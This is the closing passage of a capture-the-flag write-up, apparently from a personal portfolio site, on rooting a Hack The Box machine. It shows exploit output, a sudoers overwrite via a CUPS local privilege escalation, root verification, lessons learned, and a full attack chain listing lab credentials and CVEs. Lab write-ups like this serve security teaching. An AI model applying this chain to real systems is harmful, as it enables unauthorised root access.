+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>[*] attempt 1/12
+[*] queue  : sudo184017275
+[*] target : /etc/sudoers.d/aporterpwn117275</code></pre></div>
+<p>It succeeded on the first attempt:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>[+] ROOT achieved
+[+] sudoers: /etc/sudoers.d/aporterpwn117275</code></pre></div>
+<p>Verification:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">sudo</span> <span class="hljs-attr">-n</span> /bin/bash
+<span class="hljs-built_in">id</span></code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>uid=0(root) gid=0(root) groups=0(root)</code></pre></div>
+<hr>
+<h2 id="14-root-flag"><a href="#14-root-flag">14. Root Flag</a></h2>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">cd</span> /root
+<span class="hljs-built_in">cat</span> root.txt</code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>[REDACTED]</code></pre></div>
+<p>Machine rooted.</p>
+<hr>
+<h2 id="key-lessons"><a href="#key-lessons">Key Lessons</a></h2>
+<p>The most important lesson on this machine was not to remain stuck on one vulnerability. The first Craft authenticated RCE path produced an opaque HTTP 500, but all of the surrounding prerequisites were already confirmed. Instead of endlessly modifying that payload, checking the exact Craft release exposed CVE-2026-31857, which provided a much cleaner exploitation route.</p>
+<p>The wireless stage also demonstrated why interface state matters. Capturing from a disconnected managed interface initially produced zero packets. Once <code>wlan3</code> was explicitly moved into monitor mode and locked to channel 6, the plaintext login traffic became immediately visible.</p>
+<p>The application pivot was particularly clean because the developers effectively documented the credential-storage design in the custom module itself. Once <code>/var/www/portal/.env</code>, the database, and <code>MilesController.php</code> were available, there was no need for cracking: the intended decryption routine could simply be reproduced.</p>
+<p>Finally, privilege-escalation enumeration was targeted rather than exhaustive. <code>sudo</code> was unavailable, the SUID list was ordinary, but a root-owned CUPS 2.4.16 daemon with a world-accessible local socket provided a direct match for a known local privilege-escalation primitive.</p>
+<hr>
+<h2 id="final-attack-chain"><a href="#final-attack-chain">Final Attack Chain</a></h2>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Monitor HTB International WiFi
+        ↓
+Capture plaintext /miles/login.php POST
+        ↓
+jenny : Fl1ghtDeck2026!
+        ↓
+Craft Solo 5.9.8 control-panel access
+        ↓
+CVE-2026-31857
+        ↓
+www-data
+        ↓
+/var/www/portal/.env
+        ↓
+craftuser : CraftDB_pw_2026
+        ↓
+htbairways_settings
+        ↓
+Craft/Yii decryptByKey()
+        ↓
+aporter : Skyp0rt_Relay!26
+        ↓
+CUPS 2.4.16
+        ↓
+CVE-2026-34990
+        ↓
+sudoers overwrite
+        ↓
+root</code></pre></div>
+</div>
+<nav class="pager" aria-label="More from this section"><span></span><a href="/portfolio/writeups/htb-touch/"><small>Next</small>Touch</a></nav></article>
+</main>
+<footer><p>Raja Haiqal</p><p><a href="https://github.com/Ha1qal">GitHub</a><a href="https://www.linkedin.com/in/raja-haiqal">LinkedIn</a><a href="/portfolio/feed.xml">RSS</a></p></footer>
+</body>
+</html>
